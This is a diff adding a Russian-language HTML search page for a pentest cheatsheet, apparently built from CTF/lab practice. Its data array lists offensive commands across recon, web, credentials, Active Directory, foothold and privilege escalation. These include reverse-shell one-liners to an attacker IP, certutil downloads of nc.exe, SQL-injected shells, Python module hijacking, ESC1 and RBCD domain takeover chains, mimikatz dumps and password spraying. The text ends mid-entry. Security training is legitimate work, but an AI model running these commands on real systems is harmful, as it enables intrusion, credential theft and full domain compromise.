@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Pentest Cheatsheet — Поиск команд</title>
+<style>
+  :root {
+    --bg: #0d1117;
+    --panel: #161b22;
+    --border: #30363d;
+    --text: #c9d1d9;
+    --muted: #8b949e;
+    --accent: #58a6ff;
+    --mark: #3fb95f;
+    --mark-bg: rgba(63,185,95,0.25);
+    --chip-bg: #21262d;
+    --chip-active-bg: #1f6feb;
+    --chip-active-text: #ffffff;
+    --code-bg: #0a0e14;
+  }
+  @media (prefers-color-scheme: light) {
+    :root {
+      --bg: #ffffff;
+      --panel: #f6f8fa;
+      --border: #d0d7de;
+      --text: #24292f;
+      --muted: #57606a;
+      --accent: #0969da;
+      --mark: #1a7f37;
+      --mark-bg: rgba(26,127,55,0.15);
+      --chip-bg: #eaeef2;
+      --chip-active-bg: #0969da;
+      --chip-active-text: #ffffff;
+      --code-bg: #f6f8fa;
+    }
+  }
+  * { box-sizing: border-box; }
+  html, body {
+    height: 100%;
+    margin: 0;
+    background: var(--bg);
+    color: var(--text);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  }
+  body {
+    padding: env(safe-area-inset-top,0px) env(safe-area-inset-right,0px) env(safe-area-inset-bottom,0px) env(safe-area-inset-left,0px);
+  }
+  .wrap { max-width: 920px; margin: 0 auto; padding: 24px 16px 60px; }
+  h1 { font-size: 22px; margin: 0 0 4px; }
+  .sub { color: var(--muted); font-size: 14px; margin: 0 0 20px; }
+  .search-box {
+    position: sticky;
+    top: env(safe-area-inset-top, 0px);
+    background: var(--bg);
+    padding: 8px 0 12px;
+    z-index: 5;
+  }
+  input#q {
+    width: 100%;
+    font-size: 16px;
+    padding: 12px 14px;
+    border-radius: 10px;
+    border: 1px solid var(--border);
+    background: var(--panel);
+    color: var(--text);
+    outline: none;
+  }
+  input#q:focus { border-color: var(--accent); }
+  .chips { display: flex; flex-wrap: wrap; gap: 6px; margin-top: 10px; }
+  .chip {
+    font-size: 12px;
+    padding: 5px 10px;
+    border-radius: 999px;
+    border: 1px solid var(--border);
+    background: var(--chip-bg);
+    color: var(--text);
+    cursor: pointer;
+    user-select: none;
+    white-space: nowrap;
+  }
+  .chip.active {
+    background: var(--chip-active-bg);
+    color: var(--chip-active-text);
+    border-color: var(--chip-active-bg);
+  }
+  .count { color: var(--muted); font-size: 13px; margin: 14px 0 10px; }
+  .card {
+    border: 1px solid var(--border);
+    background: var(--panel);
+    border-radius: 10px;
+    padding: 14px 16px;
+    margin-bottom: 12px;
+  }
+  .card .meta {
+    display: flex;
+    justify-content: space-between;
+    align-items: baseline;
+    gap: 8px;
+    margin-bottom: 8px;
+    flex-wrap: wrap;
+  }
+  .card .section { font-weight: 600; font-size: 14px; }
+  .card .path { color: var(--muted); font-size: 11px; }
+  .card .desc { color: var(--muted); font-size: 13px; margin: 0 0 8px; }
+  pre {
+    margin: 0;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 10px 12px;
+    overflow-x: auto;
+    font-size: 13px;
+    line-height: 1.5;
+    position: relative;
+  }
+  code { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; white-space: pre; }
+  mark { background: var(--mark-bg); color: inherit; border-radius: 3px; padding: 0 1px; }
+  .copy-btn {
+    position: absolute;
+    top: 6px;
+    right: 6px;
+    font-size: 11px;
+    padding: 3px 8px;
+    border-radius: 6px;
+    border: 1px solid var(--border);
+    background: var(--panel);
+    color: var(--muted);
+    cursor: pointer;
+  }
+  .copy-btn:hover { color: var(--text); }
+  .empty { color: var(--muted); text-align: center; padding: 40px 0; }
+  a.backlink { color: var(--accent); text-decoration: none; font-size: 13px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>Pentest Cheatsheet — Поиск команд</h1>
+  <p class="sub">
+    <a class="backlink" href="README.md">← ко всему cheatsheet'у</a> ·
+    Все команды из всех разделов на одной странице. Ищите по инструменту,
+    технике или части команды — например <code>kerberoast</code>, <code>nxc smb</code>,
+    <code>hashcat -m</code>, <code>rbcd</code>.
+  </p>
+
+  <div class="search-box">
+    <input id="q" type="text" placeholder="Поиск команды... (например: nmap, kerberoast, linpeas)" autocomplete="off">
+    <div class="chips" id="chips"></div>
+  </div>
+
+  <div class="count" id="count"></div>
+  <div id="results"></div>
+  <div class="empty" id="empty" style="display:none;">Ничего не найдено. Попробуйте другой запрос.</div>
+</div>
+
+<script>
+const DATA = [{"category": "01-recon", "section": "1. Recon & Enumeration", "desc": "Общий порядок, который реально использовался в практике:", "cmd": "nmap (быстрый) → nmap -p- (все порты) → nmap -sC -sV -p <найденные> →\nвеб-энум / SMB-энум по найденным сервисам → поиск учётных данных", "file": "01-recon/README.md"}, {"category": "01-recon", "section": "FTP", "desc": "", "cmd": "ftp ftp://<target>\n# анонимный логин: anonymous / пустой пароль или любой email", "file": "01-recon/other-services.md"}, {"category": "01-recon", "section": "Redis (часто без аутентификации → RCE через `EVAL`/modules)", "desc": "", "cmd": "redis-cli -h <target>\n# внутри, если доступна Lua eval и NFS/SMB share смонтирован:\nEVAL \"dofile('//<attacker-ip>/test')\" 0", "file": "01-recon/other-services.md"}, {"category": "01-recon", "section": "MSSQL (через Impacket)", "desc": "", "cmd": "impacket-mssqlclient -windows-auth -debug <domain>/<user>:<password>@<target>", "file": "01-recon/other-services.md"}, {"category": "01-recon", "section": "Быстрый первый проход", "desc": "", "cmd": "nmap -Pn <target>\nnmap -Pn --max-rate 3000 <target>", "file": "01-recon/port-scanning.md"}, {"category": "01-recon", "section": "Все TCP-порты", "desc": "", "cmd": "nmap -p- <target>\nnmap -p- --max-rate 5000 -T4 <target>", "file": "01-recon/port-scanning.md"}, {"category": "01-recon", "section": "Детальный скан по найденным портам", "desc": "", "cmd": "nmap -sC -sV -p <ports> <target>\nnmap -A <target>                     # OS/version/script/traceroute разом\nnmap -T4 -Pn --max-rate 5000 <target>", "file": "01-recon/port-scanning.md"}, {"category": "01-recon", "section": "Скрипты NSE на уязвимости", "desc": "", "cmd": "nmap --script vuln <target>\nnmap -sC -sV -p 80,6498,65524 --script vuln <target>", "file": "01-recon/port-scanning.md"}, {"category": "01-recon", "section": "NetExec (nxc, бывший CrackMapExec)", "desc": "Анонимный / гостевой доступ:", "cmd": "nxc smb <target> -u '' -p '' --shares\nnxc smb <target> -u 'guest' -p '' --shares\nnxc smb <target> -u 'Guest' -p '' --shares", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "NetExec (nxc, бывший CrackMapExec)", "desc": "RID bruteforce (перечисление пользователей через SID):", "cmd": "nxc smb <target> -u 'guest' -p '' --rid-brute\nnxc smb <target> -u '' -p '' --rid-brute", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "NetExec (nxc, бывший CrackMapExec)", "desc": "Password spraying / проверка найденных кредов по списку юзеров:", "cmd": "nxc smb <target> -u users.txt -p pass.txt --continue-on-success\nnxc smb <target> -u users_domain.txt -p '<password>' --continue-on-success", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "NetExec (nxc, бывший CrackMapExec)", "desc": "Проверка валидных кредов + шары:", "cmd": "nxc smb <target> -u '<user>' -p '<password>' --shares", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "smbclient", "desc": "", "cmd": "smbclient -N -L <target>                      # список шар, null session\nsmbclient -U guest //<target>/<share>\nsmbclient -N //<target>/<share>\nsmbclient -U <user> //<target>/<share>\n# внутри сессии:\n#   ls\n#   get <file>\n#   put <file>", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "RPC", "desc": "", "cmd": "rpcclient -U \"<DOMAIN>/<user>%<password>\" <target>\n# внутри:\n#   setuserinfo2 <target_user> 23 \"<new_password>\"", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "LDAP", "desc": "", "cmd": "ldapsearch -x -H ldap://<target> -b \"dc=<domain>,dc=<tld>\" > ldapsearch.txt\ngrep 'description' ldapsearch.txt      # часто там пароли/подсказки", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "BloodHound (сбор данных для графа атак AD)", "desc": "", "cmd": "bloodhound-ce-python --zip -c All -d <domain> -u '<user>' -p'<password>' \\\n  -dc <DC-hostname> -ns <target-ip>", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "Практический воркфлоу, который использовался", "desc": "Очистка вывода `--rid-brute` в список юзернеймов:", "cmd": "cat users.txt | grep 'SidTypeUser' | sed -E 's/.*\\\\//; s/ .*//' > users_domain.txt", "file": "01-recon/smb-enum.md"}, {"category": "01-recon", "section": "Directory / file bruteforce", "desc": "", "cmd": "dirb http://<target>\ndirb http://<target>/\ndirb https://<target>/<subpath>/", "file": "01-recon/web-enum.md"}, {"category": "01-recon", "section": "Directory / file bruteforce", "desc": "С gobuster (быстрее, больше контроля):", "cmd": "gobuster dir -u http://<target> -w /usr/share/wordlists/dirb/common.txt -x php,txt,html", "file": "01-recon/web-enum.md"}, {"category": "01-recon", "section": "Vulnerability scan веб-сервера", "desc": "", "cmd": "nikto -h http://<target>/", "file": "01-recon/web-enum.md"}, {"category": "01-recon", "section": "Virtual host / поддомены (см. также [07 — DNS & file search](../07-search/README.md))", "desc": "", "cmd": "gobuster vhost -u http://<domain> \\\n  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \\\n  --append-domain", "file": "01-recon/web-enum.md"}, {"category": "01-recon", "section": "WordPress", "desc": "", "cmd": "wpscan --url http://<target>\nwpscan --url http://<target>/blog -U admin -P /usr/share/wordlists/rockyou.txt", "file": "01-recon/web-enum.md"}, {"category": "02-web", "section": "SQL Injection", "desc": "Базовый auth bypass:", "cmd": "' OR 1=1--", "file": "02-web/README.md"}, {"category": "02-web", "section": "SQL Injection", "desc": "UNION-based извлечение схемы/данных (пример из практики, 10 колонок):", "cmd": "search=1337'union+select+1,2,3,(select+group_concat(table_name)+from+information_schema.tables+where+table_schema='<db>'),5,6,7,8,9,10--+-\nsearch=1337'union+select+1,2,3,(select+*+from+<table>),5,6,7,8,9,10--+-", "file": "02-web/README.md"}, {"category": "02-web", "section": "File Upload → RCE", "desc": "payload'а):", "cmd": "shell.php  →  shell.phar / shell.php.jpg / shell.jpg.phar  (в зависимости от того,\n                как сервер определяет тип файла)", "file": "02-web/README.md"}, {"category": "02-web", "section": "File Upload → RCE", "desc": "загруженному файлу напрямую по URL.", "cmd": "nc -lnvp 9001", "file": "02-web/README.md"}, {"category": "02-web", "section": "Brute force веб-форм (Hydra)", "desc": "", "cmd": "hydra -L <userlist> -p <single_pass> <target> http-post-form \\\n  \"/wp-login.php:log=^USER^&pwd=^PWD^:Invalid username\" -t 10\n\nhydra -l <user> -P <wordlist> <target> http-post-form \\\n  \"/wp-login.php:log=^USER^&pwd=^PWD^:<failure_string>\" -t 30", "file": "02-web/README.md"}, {"category": "03-creds", "section": "Идентификация хэша", "desc": "", "cmd": "hashid <hash>", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "hashcat — режимы, реально использованные", "desc": "Примеры команд:", "cmd": "hashcat -m 0 -a 0 -O -w 3 hash.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 20 hash.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 13100 -D 1 hash.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 18200 -D 1 asrep_hashes.txt /usr/share/wordlists/rockyou.txt", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "hashcat — режимы, реально использованные", "desc": "для окружений без нормального GPU:", "cmd": "RUSTICL_ENABLE=llvmpipe hashcat -m 13100 -D 1 hash.txt /usr/share/wordlists/rockyou.txt", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "John the Ripper", "desc": "", "cmd": "john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt\njohn --format=netntlmv2 hash.txt --wordlist=rockyou.txt", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "KeePass bruteforce", "desc": "", "cmd": "python3 -m venv venv\nsource venv/bin/activate\npip install -r requirements.txt\npython bfkeepass.py -d /path/to/db.kdbx -w /usr/share/wordlists/rockyou.txt", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "Responder — захват NetNTLM-хэшей в сети", "desc": "", "cmd": "sudo responder -I tun0 -v", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "Стеганография", "desc": "", "cmd": "steghide info <file.jpg>\nsteghide extract -sf <file.jpg>", "file": "03-creds/README.md"}, {"category": "03-creds", "section": "Стеганография", "desc": "текст:", "cmd": "python3 -c \"print(''.join(chr(int(b,2)) for b in '<binary string>'.split()))\"", "file": "03-creds/README.md"}, {"category": "04-active-directory", "section": "Типичный путь атаки AD, который повторялся в практике", "desc": "", "cmd": "null/guest SMB\n   → rid-brute (список юзеров)\n   → AS-REP Roast по списку юзеров (без пароля)\n        → hashcat -m 18200\n   → полученный пароль → Kerberoast (GetUserSPNs) или password spray (nxc)\n        → hashcat -m 13100 (если Kerberoast)\n   → доступ RDP/WinRM учётки среднего уровня\n   → доп. энумерация (ldapsearch description, BloodHound) → находим путь до DA\n        - либо делегирование (RBCD/S4U) → impacket-getST → Administrator\n        - либо уязвимый ADCS-шаблон (ESC1) → certipy → сертификат Administrator\n   → impacket-wmiexec/smbexec -k -no-pass → shell от Administrator", "file": "04-active-directory/README.md"}, {"category": "04-active-directory", "section": "Поиск уязвимых шаблонов сертификатов", "desc": "", "cmd": "certipy-ad find -u '<user>@<domain>' -p '<password>' -dc-ip <dc-ip> \\\n  -vulnerable -stdout -debug", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "Запрос сертификата с произвольным UPN (ESC1)", "desc": "", "cmd": "certipy-ad req -u '<user>@<domain>' -p '<password>' \\\n  -ca <CA-name> -target <ca-server-fqdn> -dc-ip <dc-ip> \\\n  -template <VulnerableTemplate> \\\n  -upn 'Administrator@<domain>'", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "Запрос сертификата с произвольным UPN (ESC1)", "desc": "Если нужно подтвердить привязку к конкретному SID:", "cmd": "-sid 'S-1-5-21-...-500'", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "Аутентификация с полученным сертификатом", "desc": "", "cmd": "certipy-ad auth -pfx administrator.pfx -dc-ip <dc-ip>", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "Аутентификация с полученным сертификатом", "desc": "`passthecert.py`:", "cmd": "python3 passthecert.py -action modify_user -crt admin.crt -key admin.key \\\n  -target <target_user> -elevate -domain <domain> -dc-host <dc-ip>\n\n# или получить интерактивный LDAP-шелл поверх сертификата:\npython3 passthecert.py -action ldap-shell -crt admin.crt -key admin.key \\\n  -target <target_user> -elevate -domain <domain> -dc-host <dc-ip>\n#   внутри ldap-shell:\n#   add_user_to_group <target_user> \"Domain Admins\"", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "После получения членства в Domain Admins", "desc": "", "cmd": "nxc smb <dc-ip> -u '<target_user>' -p '<password>' --shares\nxfreerdp /v:<dc-ip> /u:<target_user> /p:'<password>'", "file": "04-active-directory/adcs-esc1.md"}, {"category": "04-active-directory", "section": "1. Создать подконтрольный компьютерный объект", "desc": "", "cmd": "impacket-addcomputer -computer-name 'ATTACKERSYSTEM$' \\\n  -computer-pass '<password>' -dc-ip '<dc-ip>' \\\n  '<domain>/<user>:<password>'", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "2. Настроить RBCD с целевой машины на этот компьютер", "desc": "", "cmd": "impacket-rbcd -delegate-from 'ATTACKERSYSTEM$' -delegate-to '<TARGET-DC>$' \\\n  -action 'write' -dc-ip '<dc-ip>' '<domain>/<user>:<password>'", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "3. Получить service ticket с impersonation Administrator (S4U2Self/S4U2Proxy)", "desc": "", "cmd": "impacket-getST -spn 'cifs/<target-fqdn>' -impersonate Administrator \\\n  '<domain>/ATTACKERSYSTEM$:<password>' -dc-ip <dc-ip>", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "3. Получить service ticket с impersonation Administrator (S4U2Self/S4U2Proxy)", "desc": "constrained delegation:", "cmd": "impacket-getST <domain>/<svc-user>:<password> -spn cifs/<target-fqdn> \\\n  -impersonate Administrator -dc-ip <dc-ip>", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "4. Использовать полученный ticket", "desc": "", "cmd": "export KRB5CCNAME=Administrator@cifs_<target-fqdn-underscored>@<REALM>.ccache\nimpacket-smbexec -k -no-pass <domain>/Administrator@<target-fqdn>\n# или\nimpacket-wmiexec -k -no-pass <domain>/Administrator@<target-fqdn>", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "Targeted Kerberoasting через смену пароля (см. kerberos-attacks.md)", "desc": "известным паролем, минуя brute force:", "cmd": "rpcclient -U \"<DOMAIN>/<attacker>%<password>\" <dc-ip>\n#   setuserinfo2 <target_svc_user> 23 \"<known_password>\"\nimpacket-GetUserSPNs '<domain>/<target_svc_user>:<known_password>' \\\n  -dc-ip '<dc-ip>' -request", "file": "04-active-directory/delegation-rbcd.md"}, {"category": "04-active-directory", "section": "AS-REP Roasting", "desc": "пароля:", "cmd": "impacket-GetNPUsers <domain>/ -usersfile users_domain.txt -format hashcat \\\n  -outputfile asrep_hashes.txt -dc-ip <dc-ip>\n\n# явно без пароля:\nimpacket-GetNPUsers <domain>/ -usersfile users.txt -format hashcat \\\n  -outputfile hashes.txt -no-pass -dc-ip <dc-ip>\n\n# против одного известного юзера (например Guest):\nimpacket-GetUserSPNs '<domain>/Guest' -dc-ip '<dc-ip>' -request", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "AS-REP Roasting", "desc": "Кракинг:", "cmd": "hashcat -m 18200 -D 1 asrep_hashes.txt /usr/share/wordlists/rockyou.txt", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "Kerberoasting", "desc": "service-аккаунтов с SPN):", "cmd": "impacket-GetUserSPNs '<domain>/<user>:<password>' -dc-ip '<dc-ip>' -request", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "Kerberoasting", "desc": "Кракинг (RC4, `etype 23`):", "cmd": "hashcat -m 13100 -D 1 hash.txt /usr/share/wordlists/rockyou.txt", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "Password spray после получения первого пароля", "desc": "умолчанию/политика \"смени после первого входа\"):", "cmd": "nxc smb <dc-ip> -u users_domain.txt -p '<password>' --continue-on-success", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "Принудительная смена пароля через bloodyAD / rpcclient", "desc": "Если найдена учётка с правом `ForceChangePassword` на другого юзера:", "cmd": "bloodyad --host <dc-ip> -d <domain> -u <user> -p '<password>' \\\n  set password <target_user> '<new_password>'\n\n# альтернативно через rpcclient:\nrpcclient -U \"<DOMAIN>/<user>%<password>\" <dc-ip>\n#   setuserinfo2 <target_user> 23 \"<new_password>\"", "file": "04-active-directory/kerberos-attacks.md"}, {"category": "04-active-directory", "section": "RDP", "desc": "", "cmd": "xfreerdp /v:<target> /u:<user> /p:'<password>'", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "WinRM", "desc": "", "cmd": "evil-winrm -i <target> -u <user> -p '<password>'", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "Impacket exec-семейство (с валидным Kerberos ticket, `-k -no-pass`)", "desc": "", "cmd": "export KRB5CCNAME=<ticket>.ccache\nimpacket-smbexec -k -no-pass <domain>/<user>@<target-fqdn>\nimpacket-wmiexec -k -no-pass <domain>/<user>@<target-fqdn>", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "Impacket exec-семейство (с валидным Kerberos ticket, `-k -no-pass`)", "desc": "С паролем напрямую (без Kerberos):", "cmd": "impacket-wmiexec <domain>/<user>:<password>@<target>\nimpacket-smbexec <domain>/<user>:<password>@<target>", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "MSSQL → xp_cmdshell", "desc": "", "cmd": "impacket-mssqlclient -windows-auth -debug <domain>/<user>:<password>@<target>\n# в консоли SQL:\nenable_xp_cmdshell\nxp_cmdshell whoami /priv\nxp_cmdshell powershell -command \"<reverse shell one-liner>\"", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "MSSQL → xp_cmdshell", "desc": "и дотянуть `nc.exe`:", "cmd": "cd /usr/share/windows-binaries\npython -m http.server", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "MSSQL → xp_cmdshell", "desc": "", "cmd": "xp_cmdshell certutil -urlcache -split -f http://<attacker-ip>:8000/nc.exe C:/Users/Public/nc.exe\nxp_cmdshell C:/Users/Public/nc.exe -e cmd.exe <attacker-ip> <port>", "file": "04-active-directory/lateral-movement.md"}, {"category": "04-active-directory", "section": "Файл-шары как канал для payload'ов (put/get)", "desc": "", "cmd": "smbclient -U <user> //<target>/<share>\n# put Invoke-PowerShellTcp.ps1\n# get system.txt", "file": "04-active-directory/lateral-movement.md"}, {"category": "05-foothold", "section": "msfvenom", "desc": "`linux/x86/shell_reverse_tcp`.", "cmd": "msfvenom --list payloads", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "msfvenom", "desc": "Windows x64 reverse shell (.exe):", "cmd": "msfvenom -p windows/x64/shell/reverse_tcp -f exe -o shell.exe LHOST=<ip> LPORT=<port>", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "msfvenom", "desc": "Linux x64 meterpreter (.elf):", "cmd": "msfvenom -p linux/x64/meterpreter/reverse_tcp -f elf -o shell LHOST=<ip> LPORT=443", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "Reverse shell one-liners", "desc": "", "cmd": "bash -c \"bash -i >& /dev/tcp/<ip>/<port> 0>&1\"\nmkfifo /tmp/f; nc -lvnp <port> < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "Reverse shell one-liners", "desc": "колонки, которое потом исполняется бэкенд-скриптом):", "cmd": "INSERT INTO <table> (<col>, <col2>) VALUES ('x', '$(rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <ip> <port> >/tmp/f)');", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "Листенеры", "desc": "", "cmd": "nc -lnvp <port>\nrlwrap nc -lvnp <port>                         # rlwrap = история/редактирование строки в шелле\nsocat TCP-L:<port> FILE:`tty`,raw,echo=0\nsocat TCP:<attacker-ip>:<attacker-port> EXEC:\"bash -li\",pty,stderr,sigint,setsid,sane", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "Стабилизация TTY-шелла", "desc": "", "cmd": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'\nexport TERM=xterm\n# затем:\n# Ctrl+Z   (приостановить локальный nc/соединение)\nstty raw -echo; fg", "file": "05-foothold/README.md"}, {"category": "05-foothold", "section": "Доставка файлов на цель", "desc": "", "cmd": "# на атакующей машине:\npython -m http.server\n\n# на цели (Linux):\nwget http://<attacker-ip>:8000/linpeas.sh\nchmod +x linpeas.sh\n\n# на цели (Windows):\ncertutil -urlcache -split -f http://<attacker-ip>:8000/winPEASx64.exe C:\\Users\\Public\\winPEASx64.exe", "file": "05-foothold/README.md"}, {"category": "06-privesc", "section": "Автоматический энум", "desc": "", "cmd": "wget http://<attacker-ip>:8000/linpeas.sh\nchmod +x linpeas.sh\n./linpeas.sh", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Ручные проверки", "desc": "sudo-права:", "cmd": "sudo -l", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Ручные проверки", "desc": "практики:", "cmd": "sudo vim\n# внутри:\n:!bash\n\nsudo less /etc/profile\n# !/bin/bash   (escape внутри pager'а)\n\nnmap --interactive\n# внутри:\n!sh", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Ручные проверки", "desc": "SUID/SGID бинарники:", "cmd": "find / -perm -4000 -type f 2>/dev/null\nfind / -type f \\( -perm -4000 -o -perm -2000 \\) -exec ls -la {} + 2>/dev/null", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Перехват через перезаписываемые Python-модули/PATH", "desc": "подмена модуля даёт code execution от имени целевого юзера:", "cmd": "echo \"import os;os.system(\\\"bash -c 'bash -i >& /dev/tcp/<ip>/<port> 0>&1'\\\")\" > /usr/lib/python3.8/shutil.py", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Python os.setuid (если процесс/бинарник даёт запуск python с root)", "desc": "", "cmd": "import os\nos.setuid(0)\nos.system('whoami')\nos.system('sh')", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Password/key hunting", "desc": "", "cmd": "cat ~/.bash_history\nfind / -name \"*.txt\" -o -name \"*config*\" 2>/dev/null | grep -vi proc\ncat /etc/crontab; ls -la /etc/cron.d/", "file": "06-privesc/linux.md"}, {"category": "06-privesc", "section": "Автоматический энум", "desc": "", "cmd": "certutil -urlcache -split -f http://<attacker-ip>:8000/winPEASx64.exe C:\\Users\\Public\\winPEASx64.exe", "file": "06-privesc/windows.md"}, {"category": "06-privesc", "section": "Права текущего токена", "desc": "", "cmd": "whoami /priv", "file": "06-privesc/windows.md"}, {"category": "06-privesc", "section": "GodPotato (локальный privesc через impersonation)", "desc": "", "cmd": "put GodPotato-NET4.exe        # через smbclient или evil-winrm upload\n.\\GodPotato-NET4.exe -cmd \"cmd /c type C:\\Users\\Administrator\\Desktop\\system.txt\"\n.\\GodPotato-NET4.exe -cmd \"cmd /c whoami\"", "file": "06-privesc/windows.md"}, {"category": "06-privesc", "section": "Mimikatz — дамп SAM / креды из памяти", "desc": "", "cmd": ".\\mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"exit\"", "file": "06-privesc/windows.md"}, {"category": "06-privesc", "section": "Поиск креды в истории PowerShell", "desc": "", "cmd": "type C:\\Users\\<user>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt", "file": "06-privesc/windows.md"}, {"category": "06-privesc", "section": "Добавление собственного администратора (если уже есть code exec)", "desc": "", "cmd": "net user <username> <password> /add\nnet localgroup administrators <username> /add", "file": "06-privesc/windows.md"}, {"category": "07-search", "section": "DNS / поддомены / vhost'ы", "desc": "на одном IP):", "cmd": "gobuster vhost -u http://<domain> \\\n  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \\\n  --append-domain", "file": "07-search/README.md"}, {"category": "07-search", "section": "DNS / поддомены / vhost'ы", "desc": "Поддомены через ffuf (альтернатива gobuster, быстрее за счёт параллелизма):", "cmd": "ffuf -u http://FUZZ.<domain> \\\n  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \\\n  -fs <размер_ответа_по_умолчанию>", "file": "07-search/README.md"}, {"category": "07-search", "section": "DNS / поддомены / vhost'ы", "desc": "Активный DNS-энум (зона, записи, trainsferы):", "cmd": "dig any <domain> @<dns-server>\ndig axfr <domain> @<dns-server>          # проверка на zone transfer\ndnsenum <domain>", "file": "07-search/README.md"}, {"category": "07-search", "section": "DNS / поддомены / vhost'ы", "desc": "Пассивная разведка поддоменов (сертификаты, публичные записи):", "cmd": "curl -s \"https://crt.sh/?q=%25.<domain>&output=json\" | jq -r '.[].name_value' | sort -u", "file": "07-search/README.md"}, {"category": "07-search", "section": "DNS / поддомены / vhost'ы", "desc": "После нахождения нового vhost'а — не забыть добавить его в `/etc/hosts`:", "cmd": "echo \"<ip>  <new-vhost>.<domain>\" | sudo tee -a /etc/hosts", "file": "07-search/README.md"}, {"category": "07-search", "section": "Поиск файлов на удалённом хосте (пост-эксплуатация)", "desc": "Linux — общий поиск по шаблону имени/содержимому:", "cmd": "find / -iname \"*.txt\" 2>/dev/null\nfind / -iname \"*flag*\" -o -iname \"*config*\" 2>/dev/null | grep -v '^/proc'\nfind / -mmin -60 -type f 2>/dev/null        # изменённые за последний час\ngrep -R -i \"password\" /etc /var/www 2>/dev/null\nlocate flag                                  # если есть mlocate/plocate база", "file": "07-search/README.md"}, {"category": "07-search", "section": "Поиск файлов на удалённом хосте (пост-эксплуатация)", "desc": "SUID/SGID-файлы (см. также [Linux privesc](../06-privesc/linux.md)):", "cmd": "find / -perm -4000 -type f 2>/dev/null", "file": "07-search/README.md"}, {"category": "07-search", "section": "Поиск файлов на удалённом хосте (пост-эксплуатация)", "desc": "Windows — поиск файлов и строк:", "cmd": "dir /s /b C:\\*flag*.txt\ndir /s /b C:\\*password*\nwhere /r C:\\ *.kdbx\nfindstr /si password *.txt *.xml *.config", "file": "07-search/README.md"}, {"category": "07-search", "section": "Поиск файлов/директорий на веб-сервере (см. также [Web enum](../01-recon/web-enum.md))", "desc": "", "cmd": "dirb http://<target>\ngobuster dir -u http://<target> -w /usr/share/wordlists/dirb/common.txt -x php,txt,bak,config", "file": "07-search/README.md"}, {"category": "07-search", "section": "SMB-шары как источник файлов (см. [SMB-энум](../01-recon/smb-enum.md))", "desc": "", "cmd": "smbclient -N -L <target>\nsmbclient -U <user> //<target>/<share>\n# recurse ON; prompt OFF; mget *     — скачать всё из шары разом", "file": "07-search/README.md"}, {"category": "root", "section": "Deploy на GitHub Pages", "desc": "", "cmd": "git init\ngit add .\ngit 